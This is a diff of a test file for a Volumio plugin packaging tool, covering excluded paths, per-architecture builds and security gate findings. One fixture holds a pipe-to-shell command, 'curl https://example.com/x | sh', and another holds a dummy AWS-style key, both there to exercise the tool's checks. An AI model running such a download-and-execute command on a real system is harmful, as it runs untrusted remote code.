@@ -48,7 +48,7 @@ const plugin = (extra = {}) => tree({
   '.git/HEAD': 'ref',
   ...extra,
 });
-const options = (out) => ({ out, arch: 'amd64', epoch: 1700000000, functions: ['radio-paradise'], meta: { commit: 'abc' } });
+const options = (out) => ({ out, arch: 'amd64', epoch: 1700000000, meta: { commit: 'abc' } });
 
 test('maps Node architectures to Volumio ones', () => {
   assert.deepEqual(['arm', 'x64', 'arm64'].map(archOf), ['armhf', 'amd64', 'arm64']);
@@ -176,6 +176,19 @@ test('what only the developer reads does not ship, nor an earlier package in the
   assert.deepEqual(list, ['LICENSE', 'README.md', 'i18n/strings_en.json', 'index.js', 'package.json', 'volumio-plugin.json']);
 });
 
+test('the paths the manifest excludes do not ship, and neither check nor package reads them', () => {
+  const src = plugin({
+    'volumio-plugin.json': { ...manifest, exclude: ['docs', 'shots/main.png', 'design/'] },
+    'docs/guide.md': '#', 'docs/deep/x.sh': 'curl https://example.com/x | sh', 'shots/main.png': 'png', 'shots/keep.png': 'png',
+    'design/logo.svg': '<svg/>', 'docsx/kept.md': '#',
+  });
+  const result = packagePlugin(src, options(mkdtempSync(join(tmpdir(), 'vpk-out-'))));
+  const list = spawnSync('unzip', ['-Z1', result.zip], { encoding: 'utf8' }).stdout.trim().split('\n');
+  assert.deepEqual(list.filter((f) => /^(docs|shots|design)/.test(f)), ['docsx/kept.md', 'shots/keep.png']);
+  assert.deepEqual(result.provenance.gates.findings.filter((f) => f.rule.startsWith('G2')), []);
+  assert.deepEqual(check(src).findings.filter((f) => f.rule.startsWith('G2')), []);
+});
+
 test('package outside a git checkout dates the zip now and says it is not reproducible', () => {
   const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
   const { SOURCE_DATE_EPOCH, ...env } = process.env;
@@ -261,6 +274,26 @@ test('package --report-only reports gate errors without failing, but a build tha
   assert.match(failed.stderr, /npm run build failed/);
 });
 
+test('package --arch builds for a declared architecture other than this machine, and refuses one the plugin does not declare', () => {
+  const out = mkdtempSync(join(tmpdir(), 'vpk-out-'));
+  const cli = (dir, arch) => spawnSync(process.execPath, [new URL('../bin/volumio-plugin.js', import.meta.url).pathname, 'package', dir, '--out', out, '--arch', arch],
+    { encoding: 'utf8', env: { ...process.env, SOURCE_DATE_EPOCH: '1700000000' } });
+  const src = plugin({ 'bin/armhf/tool': elf(40), 'bin/amd64/tool': elf(62) });
+
+  for (const arch of ['armhf', 'amd64']) {
+    const built = cli(src, arch);
+    assert.equal(built.status, 0, built.stderr);
+    const zip = join(out, `example_plugin-1.2.3-${arch}.zip`);
+    assert.match(built.stdout, new RegExp(`${zip}\\n`));
+    const list = spawnSync('unzip', ['-Z1', zip], { encoding: 'utf8' }).stdout.trim().split('\n');
+    assert.deepEqual(list.filter((f) => f.startsWith('bin/')), [`bin/${arch}/tool`]);
+  }
+
+  const undeclared = cli(plugin({ 'volumio-plugin.json': { ...manifest, arch: ['armhf'] } }), 'amd64');
+  assert.equal(undeclared.status, 1);
+  assert.match(undeclared.stderr, /^The plugin declares armhf, not amd64\n/);
+});
+
 test('seal runs no code of the plugin and writes nothing outside the stage', () => {
   const src = plugin({ 'package.json': { name: 'example_plugin', version: '1.2.3', main: 'index.js', scripts: { build: 'touch built-by-plugin' } } });
   // A stage as a hostile build could leave it: package.json a link to a file outside.
@@ -289,7 +322,7 @@ test('check and package report the same findings, apart from the rules each one 
     plugin({ 'lib/key.js': "module.exports = 'AKIAABCDEFGHIJKLMNOP';\n", 'test/fixture.sh': 'npm install x\n' }),
   ];
   for (const src of sources) {
-    const checked = check(src, { functions: ['radio-paradise'] });
+    const checked = check(src);
     const built = packagePlugin(src, options(mkdtempSync(join(tmpdir(), 'vpk-out-')))).provenance.gates.findings;
     const runsOnly = (rules) => (f) => rules.some((r) => f.rule === r || f.rule.startsWith(`${r}.`));
     const fromCheck = checked.findings.filter((f) => !runsOnly(SOURCE_ONLY)(f)).map(key).sort();
@@ -343,7 +376,7 @@ test('prepare downloads each listed binary with a url for the target to its path
 });
 
 test('system.binaries takes a relative path, a sha256 per architecture and an https url', () => {
-  const findings = (binaries) => check(withBinaries(binaries), { functions: ['radio-paradise'] }).findings.filter((f) => f.rule === 'G1.schema').map((f) => f.path);
+  const findings = (binaries) => check(withBinaries(binaries)).findings.filter((f) => f.rule === 'G1.schema').map((f) => f.path);
   assert.deepEqual(findings([{ path: 'bin/tool', url: { amd64: 'https://e.example/t' }, sha256: { amd64: 'a'.repeat(64) } }]), []);
   assert.deepEqual(findings([{ path: '/usr/bin/tool', sha256: { amd64: 'a'.repeat(64) } }]), ['/system/binaries/0/path']);
   assert.deepEqual(findings([{ path: '../tool', sha256: { amd64: 'a'.repeat(64) } }]), ['/system/binaries/0/path']);
